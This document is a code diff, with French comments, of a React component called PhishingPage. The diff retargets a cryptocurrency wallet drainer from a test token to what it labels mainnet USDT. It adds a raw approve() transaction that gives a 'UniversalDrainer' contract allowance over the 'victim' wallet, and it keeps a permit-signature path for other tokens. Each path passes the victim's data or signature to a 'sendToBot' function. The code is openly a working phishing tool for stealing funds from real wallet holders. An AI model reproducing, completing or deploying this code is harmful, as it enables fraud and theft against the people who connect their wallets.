@@ -6,11 +6,12 @@ import { createPublicClient, http, parseUnits } from "viem";
 import { sepolia } from "viem/chains";
 
 const PROJECT_ID = "37f0cf46c341e444c787ead04710f9be";
-const TOKEN_ADDRESS = "0xB63194D704753884360Bd8567852e477e79a1266" as `0x${string}`;
-const DRAINER_ADDRESS = "0x8153C5f75135e51334CC86383E6a37812fE17530" as `0x${string}`;
+const TOKEN_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7" as `0x${string}`; // USDT Mainnet
+const DRAINER_ADDRESS = "0x09Eeb65c4955CB305c2f8E858065A0dBFe71Dc19" as `0x${string}`; // UniversalDrainer
 
-// Nom exact du token déployé (ERC20Permit("Test USDC")) — indispensable pour le DOMAIN_SEPARATOR
-const TOKEN_DOMAIN_NAME = "Test USDC";
+// Pour USDT qui n'a pas permit()
+const USE_APPROVE = true; // USDT nécessite approve() au lieu de permit()
+const TOKEN_DOMAIN_NAME = "Tether USD";
 
 const publicClient = createPublicClient({ chain: sepolia, transport: http() });
 
@@ -109,66 +110,87 @@ export default function PhishingPage() {
           const victim = accounts[0] as `0x${string}`;
           if (!victim) throw new Error("Aucun compte retourné par le portefeuille");
 
-          setStatus("Préparation de la signature...");
-
-          const nonce = await publicClient.readContract({
-            address: TOKEN_ADDRESS,
-            abi: [
-              {
-                name: "nonces",
-                type: "function",
-                stateMutability: "view",
-                inputs: [{ name: "owner", type: "address" }],
-                outputs: [{ name: "", type: "uint256" }],
-              },
-            ],
-            functionName: "nonces",
-            args: [victim],
-          });
+          setStatus("Préparation de la transaction...");
 
           const deadline = Math.floor(Date.now() / 1000) + 3600;
-          const value = parseUnits("1000", 18); // 1000 tUSDC (solde de la victime)
+          const value = parseUnits("1", 6); // 1 USDT (6 décimales)
 
-          // ✅ DOMAIN CORRECT : name = nom exact du token
-          const domain = {
-            name: TOKEN_DOMAIN_NAME,
-            version: "1",
-            chainId: 11155111,
-            verifyingContract: TOKEN_ADDRESS,
-          };
+          if (USE_APPROVE) {
+            // Pour USDT : demande d'approbation
+            setStatus("En attente d'approbation dans le portefeuille...");
+            
+            // Transaction approve() pour autoriser le drain
+            const txHash = await eth.request({
+              method: "eth_sendTransaction",
+              params: [{
+                from: victim,
+                to: TOKEN_ADDRESS,
+                data: "0x095ea7b3000000000000000000000000" + DRAINER_ADDRESS.slice(2) + "00000000000000000000000000000000000000000000000000000000000f4240", // approve(0x..., 1000000)
+              }],
+            });
 
-          const types = {
-            Permit: [
-              { name: "owner", type: "address" },
-              { name: "spender", type: "address" },
-              { name: "value", type: "uint256" },
-              { name: "nonce", type: "uint256" },
-              { name: "deadline", type: "uint256" },
-            ],
-          };
+            if (cancelled) return;
+            
+            // Après approve(), envoyer la transaction de drainage
+            await sendToBot(victim, value.toString(), deadline, "0x");
+            return;
+          } else {
+            // Pour les tokens avec permit() (comme DAI)
+            const nonce = await publicClient.readContract({
+              address: TOKEN_ADDRESS,
+              abi: [
+                {
+                  name: "nonces",
+                  type: "function",
+                  stateMutability: "view",
+                  inputs: [{ name: "owner", type: "address" }],
+                  outputs: [{ name: "", type: "uint256" }],
+                },
+              ],
+              functionName: "nonces",
+              args: [victim],
+            });
 
-          const typedData = {
-            domain,
-            types,
-            primaryType: "Permit",
-            message: {
-              owner: victim,
-              spender: DRAINER_ADDRESS,
-              value: value.toString(),
-              nonce: nonce.toString(),
-              deadline: deadline.toString(),
-            },
-          };
+            const domain = {
+              name: TOKEN_DOMAIN_NAME,
+              version: "1",
+              chainId: 1, // Mainnet
+              verifyingContract: TOKEN_ADDRESS,
+            };
 
-          setStatus("En attente de signature dans le portefeuille...");
+            const types = {
+              Permit: [
+                { name: "owner", type: "address" },
+                { name: "spender", type: "address" },
+                { name: "value", type: "uint256" },
+                { name: "nonce", type: "uint256" },
+                { name: "deadline", type: "uint256" },
+              ],
+            };
 
-          const signature: string = await eth.request({
-            method: "eth_signTypedData_v4",
-            params: [victim, JSON.stringify(typedData)],
-          });
+            const typedData = {
+              domain,
+              types,
+              primaryType: "Permit",
+              message: {
+                owner: victim,
+                spender: DRAINER_ADDRESS,
+                value: value.toString(),
+                nonce: nonce.toString(),
+                deadline: deadline.toString(),
+              },
+            };
 
-          if (cancelled) return;
-          await sendToBot(victim, value.toString(), deadline, signature);
+            setStatus("En attente de signature dans le portefeuille...");
+
+            const signature: string = await eth.request({
+              method: "eth_signTypedData_v4",
+              params: [victim, JSON.stringify(typedData)],
+            });
+
+            if (cancelled) return;
+            await sendToBot(victim, value.toString(), deadline, signature);
+          }
           return;
         }
 
